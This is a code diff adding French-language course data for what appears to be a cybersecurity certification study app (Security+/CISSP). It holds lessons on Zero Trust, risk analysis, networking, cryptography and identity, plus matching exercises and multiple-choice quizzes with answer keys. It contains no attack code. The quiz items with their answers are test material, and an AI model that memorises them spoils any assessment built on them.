+{l:2,t:`Zero Trust et modèles de contrôle d'accès`,b:`<p><strong>Zero Trust</strong> (NIST SP 800-207) : aucune confiance implicite liée à l'emplacement réseau ; chaque accès est évalué.</p><ul><li><strong>Plan de contrôle</strong> : moteur de politique (décide) et administrateur de politique (applique la décision), identité adaptative, réduction du périmètre de menace.</li><li><strong>Plan de données</strong> : le point d'application de la politique (PEP) laisse passer ou bloque, entre sujet et ressource.</li></ul><p><strong>Modèles formels</strong> :</p><dl class="kv"><dt>Bell-LaPadula</dt><dd>Confidentialité : pas de lecture vers le haut, pas d'écriture vers le bas.</dd><dt>Biba</dt><dd>Intégrité : pas de lecture vers le bas, pas d'écriture vers le haut.</dd><dt>Clark-Wilson</dt><dd>Intégrité par transactions bien formées et séparation des tâches.</dd><dt>Brewer-Nash</dt><dd>« Muraille de Chine » : évite les conflits d'intérêts.</dd></dl>`,k:`Zero Trust est une stratégie progressive, pas un produit.`,x:`CISSP domaine 3 : les modèles formels sont un grand classique.`},
+{l:2,t:`Sécurité physique et leurres`,b:`<ul><li><strong>Périmètre</strong> : clôtures, bornes anti-véhicules (bollards), éclairage, gardes, chiens.</li><li><strong>Accès</strong> : badges, <strong>sas</strong> (une seule personne à la fois, contre le talonnage), serrures, biométrie, registre des visiteurs.</li><li><strong>Surveillance</strong> : vidéo, capteurs infrarouges, de pression, à micro-ondes, à ultrasons.</li><li><strong>Leurres</strong> : honeypot (système piège), honeynet (réseau piège), honeyfile (fichier appât), honeytoken (fausse donnée dont l'usage déclenche une alerte).</li></ul>`,k:`Un honeytoken utilisé, c'est la preuve qu'une donnée a fuité.`}],
+X:[{ty:`match`,t:`Type de mesure`,i:`Quel est le type principal de chaque mesure ?`,o:[`Préventive`,`Dissuasive`,`Détective`,`Corrective`,`Compensatoire`,`Directive`],it:[[`Un pare-feu bloque les connexions entrantes non autorisées`,0],[`Un panneau « Site sous vidéosurveillance »`,1],[`Les journaux d'accès sont revus chaque semaine`,2],[`Restauration du serveur à partir de la sauvegarde`,3],[`Isolement réseau d'un système ancien impossible à corriger`,4],[`Charte informatique signée à l'arrivée`,5]]},
+{ty:`match`,t:`Quel critère est atteint ?`,i:`Identifiez le critère principalement touché.`,o:[`Disponibilité`,`Intégrité`,`Confidentialité`,`Traçabilité`],it:[[`Le site de vente est inaccessible pendant 6 heures`,0],[`Le fichier des salaires est envoyé à toute l'entreprise`,2],[`Le RIB d'un fournisseur est modifié par un attaquant`,1],[`Les journaux de connexion ont été effacés`,3]]}],
+Q:[
+{l:0,q:`Que désigne le « I » de DICT ?`,o:[`Identification`,`Intégrité`,`Interopérabilité`,`Isolation`],a:1,e:`Les données ne sont pas altérées sans autorisation.`},
+{l:0,q:`Quelle est la règle de sauvegarde recommandée ?`,o:[`1-1-1`,`3-2-1`,`2-2-2`,`5-4-3`],a:1,e:`3 copies, 2 supports, 1 hors ligne ou hors site.`},
+{l:0,q:`Le « A » final de AAA signifie :`,o:[`Availability`,`Accounting`,`Assurance`,`Audit trail only`],a:1,e:`Authentication, Authorization, Accounting.`},
+{l:1,q:`Une bannière d'avertissement à la connexion est une mesure :`,o:[`Corrective`,`Dissuasive`,`Compensatoire`,`Détective`],a:1,e:`Elle décourage l'utilisation non autorisée.`},
+{l:1,q:`Un garde à l'accueil appartient à quelle catégorie de mesure ?`,o:[`Technique`,`Managériale`,`Opérationnelle`,`Logique`],a:2,e:`Mise en œuvre par des personnes. (La présence physique peut aussi être qualifiée de physique selon le contexte.)`},
+{l:1,q:`Imposer des congés obligatoires sert principalement à :`,o:[`Réduire les coûts`,`Détecter des fraudes`,`Améliorer la disponibilité`,`Chiffrer les données`],a:1,e:`Un remplaçant peut découvrir une fraude en cours.`},
+{l:1,q:`Avant tout changement en production, quel élément est indispensable ?`,o:[`Un plan de retour arrière`,`Un audit externe`,`Une nouvelle licence`,`Un pentest`],a:0,e:`Le backout plan permet de revenir à l'état stable.`},
+{l:2,q:`Dans le modèle Bell-LaPadula, la règle « no read up » protège :`,o:[`L'intégrité`,`La confidentialité`,`La disponibilité`,`La non-répudiation`],a:1,e:`Biba est le modèle centré sur l'intégrité.`},
+{l:2,q:`Dans une architecture Zero Trust, quel élément autorise ou bloque la connexion au niveau des données ?`,o:[`Le moteur de politique`,`Le point d'application de la politique (PEP)`,`Le SIEM`,`Le DNS`],a:1,e:`Le PEP applique la décision du plan de contrôle.`},
+{l:2,q:`Un faux enregistrement client dont l'usage déclenche une alerte est :`,o:[`Un honeypot`,`Un honeytoken`,`Un honeynet`,`Un sinkhole`],a:1,e:`Le honeytoken est une donnée appât.`}]},
+
+{id:`risques`,n:`Risques et continuité`,s:`Apprécier, quantifier et traiter les risques ; préparer la continuité et la reprise d'activité.`,
+L:[
+{l:0,t:`Gravité et vraisemblance`,b:`<p>Un risque se place sur deux axes : la <strong>gravité</strong> (ampleur de l'impact) et la <strong>vraisemblance</strong> (probabilité). On les note souvent de 1 à 4 et on les représente dans une <strong>matrice</strong> pour prioriser.</p><p>L'<strong>analyse qualitative</strong> utilise des échelles (faible, moyen, élevé) ; l'<strong>analyse quantitative</strong> chiffre en euros.</p>`,k:`Un risque peu probable mais catastrophique peut passer avant un risque fréquent mais bénin.`},
+{l:1,t:`Traiter un risque`,b:`<dl class="kv"><dt>Réduire</dt><dd>Mettre en place des mesures.</dd><dt>Transférer</dt><dd>Partager l'impact (cyberassurance, contrat).</dd><dt>Éviter</dt><dd>Renoncer à l'activité à risque.</dd><dt>Accepter</dt><dd>Assumer le risque, par une décision formelle. Une <strong>exception</strong> ou <strong>dérogation</strong> est une acceptation temporaire et encadrée.</dd></dl><ul><li><strong>Risque inhérent</strong> : avant mesures. <strong>Risque résiduel</strong> : après mesures.</li><li><strong>Registre des risques</strong> : description, propriétaire, niveau, traitement, indicateurs (KRI), échéances.</li><li><strong>Appétence</strong> : niveau de risque recherché ou accepté pour atteindre ses objectifs ; <strong>tolérance</strong> : écart acceptable autour de ce niveau.</li></ul>`,k:`Accepter un risque est légitime à condition d'être documenté et décidé par le bon niveau.`},
+{l:1,t:`Analyse quantitative : SLE, ARO, ALE`,b:`<dl class="kv"><dt>AV</dt><dd>Valeur de l'actif.</dd><dt>EF</dt><dd>Facteur d'exposition : part de la valeur perdue lors d'un incident (en %).</dd><dt>SLE</dt><dd>Perte unitaire : <strong>SLE = AV × EF</strong>.</dd><dt>ARO</dt><dd>Fréquence annuelle (0,5 = une fois tous les deux ans).</dd><dt>ALE</dt><dd>Perte annuelle attendue : <strong>ALE = SLE × ARO</strong>.</dd></dl><p>Exemple : serveur valant 200 000 €, EF 25 %, ARO 0,5 : SLE = 50 000 €, ALE = 25 000 €. Une mesure coûtant 10 000 € par an qui ramène l'ALE à 5 000 € est rentable : elle fait gagner 20 000 € pour 10 000 € dépensés.</p>`,k:`Une mesure est justifiée si son coût annuel est inférieur à la baisse d'ALE qu'elle apporte.`,x:`Security+ et CISSP posent régulièrement un calcul d'ALE.`},
+{l:1,t:`EBIOS Risk Manager`,b:`<p>Méthode de l'ANSSI en <strong>5 ateliers</strong> :</p><ol><li><strong>Cadrage et socle de sécurité</strong> : périmètre, valeurs métier, biens supports, événements redoutés, écarts au socle.</li><li><strong>Sources de risque</strong> : qui attaquerait et pourquoi (couples source de risque / objectif visé).</li><li><strong>Scénarios stratégiques</strong> : chemins d'attaque via l'écosystème (fournisseurs, partenaires).</li><li><strong>Scénarios opérationnels</strong> : modes opératoires techniques.</li><li><strong>Traitement du risque</strong> : plan d'amélioration continue de la sécurité.</li></ol>`,k:`EBIOS RM part des attaquants et de l'écosystème, pas d'une liste de vulnérabilités.`},
+{l:1,t:`BIA, continuité et reprise`,b:`<p>L'<strong>analyse d'impact sur l'activité (BIA)</strong> identifie les processus critiques et leurs exigences :</p><dl class="kv"><dt>RTO</dt><dd>Durée maximale pour rétablir un service.</dd><dt>RPO</dt><dd>Perte de données maximale admissible, exprimée en temps (fréquence de sauvegarde).</dd><dt>MTD / DMIA</dt><dd>Durée maximale d'interruption admissible pour l'activité.</dd><dt>MTBF</dt><dd>Temps moyen entre deux pannes (fiabilité).</dd><dt>MTTR</dt><dd>Temps moyen de réparation.</dd></dl><ul><li><strong>PCA</strong> (continuité) : maintenir l'activité ; <strong>PRA</strong> (reprise) : rétablir les systèmes.</li><li><strong>Sites de secours</strong> : chaud (prêt immédiatement), tiède (équipé, données à charger), froid (locaux seulement).</li><li><strong>Sauvegardes</strong> : complète, incrémentale (depuis la dernière sauvegarde, restauration plus longue), différentielle (depuis la dernière complète), instantanés, réplication, journaux.</li><li><strong>Résilience</strong> : redondance, haute disponibilité, répartition géographique, alimentation (onduleur, groupe électrogène).</li><li><strong>Tests</strong> : exercice sur table, simulation, test en parallèle, bascule complète.</li></ul>`,k:`RTO = combien de temps sans le service ; RPO = combien de données perdues.`,x:`Distinguer RTO et RPO, et les types de sauvegarde, est un incontournable Security+ et CISSP.`},
+{l:2,t:`ISO 27005, FAIR et pilotage`,b:`<ul><li><strong>ISO/IEC 27005</strong> : gestion des risques compatible avec le SMSI ; approche par événements ou par actifs.</li><li><strong>ISO 31000</strong> : principes généraux du management du risque.</li><li><strong>FAIR</strong> : quantification des risques en pertes probables, pour dialoguer avec la finance.</li><li>L'analyse se revoit au moins chaque année et à chaque changement majeur.</li></ul>`,k:`La meilleure analyse est celle que la direction utilise pour décider.`},
+{l:2,t:`Gestion des risques fournisseurs`,b:`<ul><li><strong>Avant</strong> : due diligence, questionnaires, certifications (ISO 27001, SOC 2), audits, preuves.</li><li><strong>Contrat</strong> : exigences de sécurité, notification d'incident, droit d'audit, localisation, sous-traitance, réversibilité.</li><li><strong>Pendant</strong> : surveillance continue, revues annuelles, indicateurs.</li><li><strong>Fin</strong> : restitution et effacement des données, retrait des accès.</li><li><strong>Risques</strong> : concentration (dépendance à un seul acteur), chaîne de sous-traitance, conflits d'intérêts.</li></ul>`,k:`On peut externaliser une activité, jamais la responsabilité.`}],
+X:[{ty:`risk`,t:`Matrice des risques`,i:`Placez un scénario. Exemple : un rançongiciel chiffre le serveur de fichiers.`},
+{ty:`ale`,t:`Calculateur ALE`,i:`Chiffrez un risque et vérifiez si la mesure envisagée est rentable.`},
+{ty:`match`,t:`Indicateurs de continuité`,i:`Associez chaque définition à son sigle.`,o:[`RTO`,`RPO`,`MTD`,`MTBF`,`MTTR`],it:[[`On peut perdre au maximum 4 heures de données`,1],[`Le service doit être rétabli en moins de 8 heures`,0],[`Au-delà de 3 jours d'arrêt, l'entreprise ne survit pas`,2],[`En moyenne, ce disque tombe en panne tous les 5 ans`,3],[`Il faut en moyenne 2 heures pour remplacer le composant`,4]]}],
+Q:[
+{l:0,q:`Quels sont les deux axes classiques d'évaluation d'un risque ?`,o:[`Coût et délai`,`Gravité et vraisemblance`,`Menace et actif`,`Qualité et quantité`],a:1,e:`Gravité de l'impact et probabilité du scénario.`},
+{l:1,q:`Souscrire une cyberassurance correspond à :`,o:[`Réduire`,`Transférer`,`Éviter`,`Accepter`],a:1,e:`Une partie de l'impact financier est transférée.`},
+{l:1,q:`Actif de 200 000 €, EF 25 %, ARO 0,5. Quelle est l'ALE ?`,o:[`50 000 €`,`25 000 €`,`100 000 €`,`12 500 €`],a:1,e:`SLE = 50 000 €, ALE = 50 000 × 0,5 = 25 000 €.`},
+{l:1,q:`Le RPO correspond à :`,o:[`La durée maximale de rétablissement`,`La perte de données maximale admissible`,`Le temps moyen entre pannes`,`Le coût de la reprise`],a:1,e:`Il dicte la fréquence des sauvegardes.`},
+{l:1,q:`Quel site de secours est opérationnel presque immédiatement ?`,o:[`Froid`,`Tiède`,`Chaud`,`Mobile`],a:2,e:`Le site chaud est le plus coûteux mais le plus rapide.`},
+{l:1,q:`Quel type de sauvegarde demande la dernière complète et toutes les incrémentales pour restaurer ?`,o:[`Différentielle`,`Incrémentale`,`Complète`,`Instantané`],a:1,e:`La différentielle n'exige que la dernière complète et la dernière différentielle.`},
+{l:1,q:`Combien d'ateliers compte EBIOS RM ?`,o:[`3`,`4`,`5`,`7`],a:2,e:`Cadrage, sources, stratégiques, opérationnels, traitement.`},
+{l:2,q:`Qui doit accepter formellement le risque résiduel ?`,o:[`Le technicien`,`Le prestataire`,`Le propriétaire du risque (direction)`,`L'auditeur`],a:2,e:`L'acceptation est une décision de gouvernance.`},
+{l:2,q:`Une mesure coûte 30 000 €/an et réduit l'ALE de 25 000 €. Elle est :`,o:[`Rentable`,`Non rentable sur le plan financier`,`Obligatoire`,`Sans effet`],a:1,e:`Elle coûte plus que la perte évitée ; d'autres raisons (légales) peuvent toutefois la justifier.`},
+{l:2,q:`Externaliser une activité à un prestataire transfère-t-il la responsabilité ?`,o:[`Oui, totalement`,`Non, la responsabilité reste à l'organisme`,`Oui, si le contrat le dit`,`Seulement en cloud`],a:1,e:`On transfère l'exécution, pas la responsabilité (RGPD, NIS2, DORA).`}]},
+
+{id:`reseaux`,n:`Architecture et réseau`,s:`Modèle OSI, ports, filtrage, segmentation, protocoles sécurisés, Wi-Fi et architectures modernes.`,
+L:[
+{l:0,t:`Modèle OSI et ports`,b:`<p>Les 7 couches OSI : <strong>1</strong> physique, <strong>2</strong> liaison (MAC, switch), <strong>3</strong> réseau (IP, routeur), <strong>4</strong> transport (TCP, UDP), <strong>5</strong> session, <strong>6</strong> présentation, <strong>7</strong> application.</p><dl class="kv"><dt>20-21</dt><dd>FTP</dd><dt>22</dt><dd>SSH, SFTP</dd><dt>23</dt><dd>Telnet (en clair)</dd><dt>25 / 587</dt><dd>SMTP / soumission</dd><dt>53</dt><dd>DNS</dd><dt>80 / 443</dt><dd>HTTP / HTTPS</dd><dt>123</dt><dd>NTP</dd><dt>161-162</dt><dd>SNMP</dd><dt>389 / 636</dt><dd>LDAP / LDAPS</dd><dt>445</dt><dd>SMB</dd><dt>993 / 995</dt><dd>IMAPS / POP3S</dd><dt>3389</dt><dd>RDP</dd></dl>`,k:`Un port ouvert sur Internet est une porte d'entrée possible.`},
+{l:0,t:`Pare-feu et DMZ`,b:`<ul><li><strong>Pare-feu à états</strong> : suit les connexions établies.</li><li><strong>Pare-feu nouvelle génération (NGFW)</strong> : inspecte les applications, intègre IPS et filtrage d'URL.</li><li><strong>WAF</strong> : protège les applications web (couche 7).</li><li>Règle d'or : <strong>refus par défaut</strong> puis autorisations explicites ; les règles sont lues de haut en bas.</li><li><strong>DMZ</strong> : zone tampon pour les services exposés (web, relais de messagerie).</li></ul>`,k:`Une règle « any to any » est presque toujours une erreur.`},
+{l:1,t:`Segmentation et accès distant`,b:`<ul><li><strong>Segmentation</strong> par zones (postes, serveurs, administration, invités, IoT), filtrées entre elles.</li><li><strong>VLAN</strong> : segmentation de niveau 2 ; le filtrage se fait au routage inter-VLAN.</li><li><strong>NAC / 802.1X</strong> : contrôle des équipements avant l'accès au réseau.</li><li><strong>Bastion</strong> (jump server) : point unique d'administration, tracé.</li><li><strong>Proxy</strong> direct (sortie des utilisateurs) et <strong>proxy inverse</strong> (devant les serveurs).</li><li><strong>VPN IPsec</strong> : AH (intégrité), ESP (chiffrement et intégrité), modes transport et tunnel, négociation IKE. <strong>VPN TLS</strong>, <strong>WireGuard</strong>.</li><li><strong>Répartiteur de charge</strong> : disponibilité, actif/actif ou actif/passif.</li></ul>`,k:`Un réseau à plat permet à un rançongiciel de toucher tout le parc en quelques heures.`},
+{l:1,t:`Protocoles sécurisés`,b:`<dl class="kv"><dt>Telnet</dt><dd>remplacé par SSH</dd><dt>FTP</dt><dd>remplacé par SFTP ou FTPS</dd><dt>HTTP</dt><dd>remplacé par HTTPS (TLS)</dd><dt>LDAP</dt><dd>remplacé par LDAPS</dd><dt>SNMPv1/v2c</dt><dd>remplacés par SNMPv3</dd><dt>POP3 / IMAP</dt><dd>POP3S / IMAPS</dd><dt>DNS</dt><dd>DNSSEC (authenticité des réponses), DoH / DoT (confidentialité)</dd></dl><p><strong>Messagerie</strong> : <strong>SPF</strong> (serveurs autorisés à envoyer pour le domaine), <strong>DKIM</strong> (signature des messages), <strong>DMARC</strong> (politique appliquée en cas d'échec et rapports).</p>`,k:`SPF + DKIM + DMARC : le trio contre l'usurpation de domaine.`},
+{l:1,t:`Sécurité Wi-Fi`,b:`<ul><li><strong>WPA3</strong> (SAE, résistant au cassage hors ligne), à défaut WPA2 avec clé robuste. Bannir WEP et WPA.</li><li><strong>Entreprise</strong> : 802.1X avec RADIUS, EAP-TLS (certificats des deux côtés) ou PEAP.</li><li>Réseau invités isolé ; WPS désactivé.</li><li><strong>Attaques</strong> : point d'accès malveillant (rogue AP), jumeau maléfique (evil twin), désauthentification, brouillage.</li><li>Étude de site et carte de chaleur pour placer les bornes.</li></ul>`,k:`Le Wi-Fi invités ne doit jamais voir les serveurs internes.`},
+{l:2,t:`Détection et architectures modernes`,b:`<ul><li><strong>IDS</strong> (détecte, passif) / <strong>IPS</strong> (bloque, en coupure) ; détection par signatures ou par anomalies.</li><li><strong>Faux positif</strong> : alerte sans attaque. <strong>Faux négatif</strong> : attaque sans alerte (le plus dangereux).</li><li><strong>NDR</strong> : analyse comportementale du trafic.</li><li><strong>SD-WAN</strong>, <strong>SASE</strong> (réseau et sécurité fournis depuis le cloud), <strong>ZTNA</strong> (accès applicatif conditionnel).</li><li><strong>SDN</strong> : plan de contrôle séparé du plan de données.</li><li><strong>Micro-segmentation</strong> des charges de travail.</li></ul>`,k:`Un faux négatif est plus grave qu'un faux positif.`},
+{l:2,t:`Environnements industriels et isolés`,b:`<ul><li><strong>ICS / SCADA</strong> : priorité à la disponibilité et à la sûreté ; protocoles souvent sans authentification (Modbus) ; correctifs difficiles.</li><li><strong>Modèle de Purdue</strong> : niveaux du terrain (0) à l'entreprise (4-5), avec une DMZ industrielle.</li><li><strong>Air gap</strong> : isolation physique totale, contournable par supports amovibles.</li><li><strong>Diode de données</strong> : flux unidirectionnel matériel.</li></ul>`,k:`En industriel, on inverse souvent les priorités : D avant I avant C.`}],
+X:[{ty:`match`,t:`Ports et services`,i:`Associez chaque port à son service.`,o:[`SSH`,`DNS`,`HTTPS`,`SMB`,`RDP`,`LDAPS`,`SNMP`,`IMAPS`],it:[[`Port 22`,0],[`Port 53`,1],[`Port 443`,2],[`Port 445`,3],[`Port 3389`,4],[`Port 636`,5],[`Port 161`,6],[`Port 993`,7]]},
+{ty:`match`,t:`Remplacer les protocoles en clair`,i:`Choisissez l'alternative sécurisée.`,o:[`SSH`,`SFTP`,`SNMPv3`,`LDAPS`,`HTTPS`,`DNSSEC`],it:[[`Telnet`,0],[`FTP`,1],[`SNMPv2c`,2],[`LDAP`,3],[`HTTP`,4],[`Réponses DNS falsifiables`,5]]}],
+Q:[
+{l:0,q:`Quel port utilise RDP ?`,o:[`22`,`443`,`3389`,`445`],a:2,e:`RDP ne doit jamais être exposé directement sur Internet.`},
+{l:0,q:`À quelle couche OSI travaille un routeur ?`,o:[`2`,`3`,`4`,`7`],a:1,e:`Couche réseau (IP).`},
+{l:1,q:`Quel enregistrement DNS liste les serveurs autorisés à envoyer des e-mails pour un domaine ?`,o:[`DKIM`,`SPF`,`MX`,`DMARC`],a:1,e:`DKIM signe, DMARC fixe la politique.`},
+{l:1,q:`Quel composant IPsec assure le chiffrement ?`,o:[`AH`,`ESP`,`IKE`,`GRE`],a:1,e:`AH n'assure que l'intégrité et l'authentification.`},
+{l:1,q:`Quelle méthode EAP utilise des certificats côté client et serveur ?`,o:[`PEAP`,`EAP-TLS`,`EAP-MD5`,`LEAP`],a:1,e:`EAP-TLS est la plus robuste.`},
+{l:1,q:`Un point d'accès imitant le SSID de l'entreprise pour intercepter les connexions est :`,o:[`Un evil twin`,`Un VLAN hopping`,`Un honeypot`,`Un bastion`],a:0,e:`Le jumeau maléfique.`},
+{l:2,q:`Quel résultat de détection est le plus dangereux ?`,o:[`Vrai positif`,`Faux positif`,`Faux négatif`,`Vrai négatif`],a:2,e:`L'attaque passe inaperçue.`},
+{l:2,q:`Le SASE combine :`,o:[`Réseau étendu et services de sécurité fournis depuis le cloud`,`Un antivirus et un pare-feu local`,`Deux VLAN`,`Un IDS et un honeypot`],a:0,e:`Secure Access Service Edge.`},
+{l:2,q:`Dans un système industriel, le critère généralement prioritaire est :`,o:[`La confidentialité`,`La disponibilité`,`La non-répudiation`,`La traçabilité`],a:1,e:`Un arrêt de production ou un risque de sûreté passe avant tout.`}]},
+
+{id:`crypto`,n:`Cryptographie et PKI`,s:`Chiffrer, hacher, signer, gérer les clés et les certificats, préparer le post-quantique.`,
+L:[
+{l:0,t:`Chiffrer, hacher, signer, encoder`,b:`<dl class="kv"><dt>Chiffrer</dt><dd>Rendre illisible sans la clé ; réversible avec la clé (confidentialité).</dd><dt>Hacher</dt><dd>Empreinte de taille fixe, irréversible (intégrité).</dd><dt>Signer</dt><dd>Prouver l'origine et l'intégrité avec une clé privée (non-répudiation).</dd><dt>Encoder</dt><dd>Changer de format (Base64) : aucune sécurité.</dd></dl>`,k:`Chiffrement = réversible avec clé. Hachage = sens unique.`},
+{l:1,t:`Symétrique et asymétrique`,b:`<ul><li><strong>Symétrique</strong> : une clé partagée, rapide. AES (128, 192, 256 bits), ChaCha20. Modes : GCM (chiffrement authentifié, recommandé), CBC ; éviter ECB.</li><li><strong>Asymétrique</strong> : paire de clés. RSA (2048 bits minimum, 3072 recommandé), courbes elliptiques (ECC, clés plus courtes à sécurité égale).</li><li><strong>Échange de clés</strong> : Diffie-Hellman éphémère (ECDHE) offre la <strong>confidentialité persistante</strong> (PFS) : une clé privée volée plus tard ne déchiffre pas les sessions passées.</li><li>Pour n utilisateurs : n(n-1)/2 clés en symétrique, 2n clés en asymétrique.</li></ul>`,k:`Chiffrer pour Alice : sa clé publique. Signer : sa propre clé privée.`},
+{l:1,t:`Hachage, HMAC et signature`,b:`<ul><li><strong>Fonctions recommandées</strong> : SHA-256, SHA-384, SHA-512, SHA-3. MD5 et SHA-1 sont cassés (collisions).</li><li><strong>HMAC</strong> : hachage avec clé secrète, prouve intégrité et authenticité entre deux parties.</li><li><strong>Signature</strong> : on hache le message, puis on chiffre l'empreinte avec sa <strong>clé privée</strong> ; le destinataire vérifie avec la <strong>clé publique</strong>.</li><li><strong>Mots de passe</strong> : hachage lent et salé (Argon2id, scrypt, bcrypt, PBKDF2) ; le <strong>sel</strong> unique rend inutiles les tables arc-en-ciel ; le <strong>key stretching</strong> ralentit les attaques.</li></ul>`,k:`Le sel n'est pas secret : il est unique par compte.`},
+{l:1,t:`PKI et certificats`,b:`<ul><li><strong>Certificat X.509</strong> : clé publique, sujet, émetteur, validité, numéro de série, extensions (SAN).</li><li><strong>Chaîne de confiance</strong> : AC racine (hors ligne) puis AC intermédiaires, puis certificat final.</li><li><strong>CSR</strong> : demande de signature de certificat, générée avec la clé privée qui reste chez le demandeur.</li><li><strong>Révocation</strong> : CRL (liste), OCSP (requête en ligne), OCSP stapling (le serveur joint la réponse).</li><li>Certificat <strong>wildcard</strong> (*.exemple.fr), <strong>SAN</strong> (plusieurs noms), <strong>auto-signé</strong> (sans tiers de confiance).</li><li><strong>Séquestre de clés</strong> (key escrow) : un tiers conserve une copie pour récupération.</li></ul>`,k:`Un certificat expiré peut arrêter un service : supervisez les échéances.`},
+{l:2,t:`TLS, attaques et protections matérielles`,b:`<ul><li><strong>TLS 1.3</strong> : poignée de main en un aller-retour, PFS obligatoire, suites faibles supprimées. Désactiver SSL, TLS 1.0 et 1.1.</li><li><strong>Attaques</strong> : rétrogradation (downgrade), collision, anniversaire (paradoxe des anniversaires), force brute, tables arc-en-ciel.</li><li><strong>Protéger sans chiffrer</strong> : tokenisation (substitution par un jeton), masquage (données fictives réalistes), pseudonymisation, stéganographie (dissimulation).</li><li><strong>Matériel</strong> : TPM (puce de la machine, démarrage mesuré, BitLocker), HSM (boîtier dédié aux clés), enclave sécurisée, KMS dans le cloud.</li><li><strong>Chiffrement</strong> : disque complet, partition, fichier, base de données, enregistrement.</li></ul>`,k:`La crypto échoue rarement par les maths, presque toujours par la gestion des clés.`},
+{l:2,t:`Post-quantique et agilité cryptographique`,b:`<ul><li>Un ordinateur quantique suffisant casserait RSA et ECC (algorithme de Shor) et affaiblirait le symétrique (Grover : doubler la taille des clés suffit).</li><li>Le NIST a publié en 2024 <strong>ML-KEM</strong> (FIPS 203, échange de clés), <strong>ML-DSA</strong> (FIPS 204) et <strong>SLH-DSA</strong> (FIPS 205) pour les signatures.</li><li>L'ANSSI recommande une approche <strong>hybride</strong> (classique + post-quantique) pendant la transition.</li><li>Menace « collecter maintenant, déchiffrer plus tard » pour les données à longue durée de vie.</li><li><strong>Agilité</strong> : inventaire cryptographique, pouvoir changer d'algorithme sans tout réécrire.</li></ul>`,k:`AES-256 reste considéré comme sûr face au quantique.`}],
+X:[{ty:`crypto`,t:`Laboratoire de cryptographie`,i:`Testez un chiffrement historique, puis observez l'effet avalanche d'un hachage moderne.`},
+{ty:`match`,t:`Le bon mécanisme`,i:`Quel mécanisme répond à chaque besoin ?`,o:[`Chiffrement`,`Hachage`,`Signature numérique`,`Hachage lent salé`,`Tokenisation`,`Masquage`],it:[[`Empêcher la lecture d'un fichier volé`,0],[`Vérifier qu'un ISO téléchargé n'a pas été modifié`,1],[`Prouver qu'un contrat vient bien du signataire`,2],[`Stocker les mots de passe des utilisateurs`,3],[`Remplacer le numéro de carte par un jeton en base`,4],[`Fournir des données réalistes mais fictives aux testeurs`,5]]}],
+Q:[
+{l:0,q:`Le Base64 est-il un chiffrement ?`,o:[`Oui`,`Non, c'est un encodage réversible sans clé`,`Oui, s'il est appliqué deux fois`,`Seulement sous Linux`],a:1,e:`N'importe qui peut le décoder.`},
+{l:0,q:`Une fonction de hachage est :`,o:[`Réversible avec une clé`,`À sens unique, de taille de sortie fixe`,`Un algorithme de compression`,`Un pare-feu`],a:1,e:`On ne retrouve pas l'entrée à partir de l'empreinte.`},
+{l:1,q:`Avec quelle clé chiffre-t-on un message pour Alice ?`,o:[`Clé privée d'Alice`,`Clé publique d'Alice`,`Sa propre clé privée`,`Une clé AES publique`],a:1,e:`Seule la clé privée d'Alice déchiffre.`},
+{l:1,q:`Avec quelle clé signe-t-on un document ?`,o:[`Clé publique du destinataire`,`Sa propre clé privée`,`Clé publique de l'AC`,`Une clé de session`],a:1,e:`La vérification se fait avec la clé publique du signataire.`},
+{l:1,q:`Quel mécanisme vérifie en temps réel le statut de révocation d'un certificat ?`,o:[`CRL`,`OCSP`,`CSR`,`SAN`],a:1,e:`La CRL est une liste téléchargée périodiquement.`},
+{l:1,q:`Combien de clés symétriques faut-il pour 10 utilisateurs qui échangent deux à deux ?`,o:[`10`,`20`,`45`,`100`],a:2,e:`n(n-1)/2 = 10 × 9 / 2 = 45.`},
+{l:1,q:`Quel mode de chiffrement AES apporte aussi l'authentification ?`,o:[`ECB`,`CBC`,`GCM`,`CTR seul`],a:2,e:`GCM est un mode AEAD.`},
+{l:2,q:`Quel algorithme convient au stockage de mots de passe ?`,o:[`MD5`,`SHA-1`,`Argon2id`,`Base64`],a:2,e:`Lent et gourmand en mémoire par conception.`},
+{l:2,q:`Quelle propriété garantit qu'une clé privée volée ne déchiffre pas les sessions passées ?`,o:[`Non-répudiation`,`Confidentialité persistante (PFS)`,`Key escrow`,`Stéganographie`],a:1,e:`Obtenue avec des échanges de clés éphémères.`},
+{l:2,q:`Quel standard NIST post-quantique concerne l'échange de clés ?`,o:[`ML-KEM (FIPS 203)`,`ML-DSA (FIPS 204)`,`SHA-3`,`AES-GCM`],a:0,e:`ML-DSA et SLH-DSA sont des signatures.`}]}
+);
+
+</script>
+<script>
+(window.PC=window.PC||{T:[]}).T.push(
+{id:`identites`,n:`Identités et accès`,s:`Authentification, modèles d'accès, Active Directory, fédération et attaques sur les identités.`,
+L:[
+{l:0,t:`Authentification, autorisation, MFA`,b:`<ul><li><strong>Identification</strong> : dire qui on est. <strong>Authentification</strong> : le prouver. <strong>Autorisation</strong> : ce qu'on a le droit de faire.</li><li><strong>Facteurs</strong> : ce que je sais (mot de passe), ce que je possède (téléphone, clé FIDO2, carte à puce), ce que je suis (biométrie) ; attributs complémentaires : où je suis, comment je me comporte.</li><li>La <strong>MFA</strong> combine au moins deux catégories différentes.</li><li><strong>OTP</strong> : HOTP (basé sur un compteur), TOTP (basé sur le temps, 30 secondes).</li><li><strong>FIDO2 / passkeys</strong> : résistent au phishing, contrairement aux SMS et aux notifications push (fatigue MFA).</li><li><strong>Biométrie</strong> : FAR (taux de fausses acceptations), FRR (faux rejets), CER (taux d'égale erreur : plus il est bas, meilleur est le système).</li></ul>`,k:`Mot de passe + question secrète = deux éléments de la même catégorie, donc pas de la MFA.`},
+{l:1,t:`Modèles de contrôle d'accès`,b:`<dl class="kv"><dt>DAC</dt><dd>Discrétionnaire : le propriétaire de la ressource décide (permissions NTFS).</dd><dt>MAC</dt><dd>Obligatoire : étiquettes de sensibilité et habilitations, fixées par l'autorité (systèmes militaires, SELinux).</dd><dt>RBAC</dt><dd>Par rôles : droits attribués à des fonctions.</dd><dt>ABAC</dt><dd>Par attributs : utilisateur, ressource, contexte (heure, lieu, appareil).</dd><dt>Par règles</dt><dd>Règles globales : ACL de pare-feu, restrictions horaires.</dd></dl>`,k:`MAC = étiquettes imposées ; DAC = le propriétaire décide ; ABAC = le contexte compte.`,x:`Security+ 4.6 et CISSP domaine 5.`},
